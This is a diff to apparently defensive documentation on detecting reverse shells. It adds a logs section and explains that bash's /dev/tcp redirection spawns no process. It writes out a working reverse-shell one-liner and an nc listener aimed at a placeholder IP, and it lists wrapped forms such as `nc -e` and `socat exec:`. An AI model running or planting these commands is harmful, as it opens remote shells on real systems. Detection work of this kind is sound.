@@ -11,6 +11,10 @@ attack: ["T1059.004", "T1059.006"]
 > 2. Add a process rule for the wrapped forms (`bash -c`, `nc -e`, `python -c`, `socat exec:`) built from what every variant of each payload shares.
 > 3. Exclude container health checks that use `/dev/tcp` in a [filter file](/docs/filtering) by destination instead of command line.
 
+## Logs to collect
+
+<LogsToCollect />
+
 ## Shell redirection leaves no process
 
 A web shell or a command injection bug gives an attacker one command at a time. The first thing they run is a reverse shell back to a listener such as `nc -lvnp 443` on 203.0.113.10. The classic payload is `bash -i >& /dev/tcp/203.0.113.10/443 0>&1`, and `/dev/tcp` isn't a file at all. Bash itself opens the socket when it sees that path in a redirection. Bash starts no process with `/dev/tcp` in its arguments when someone types the line into an interactive shell.
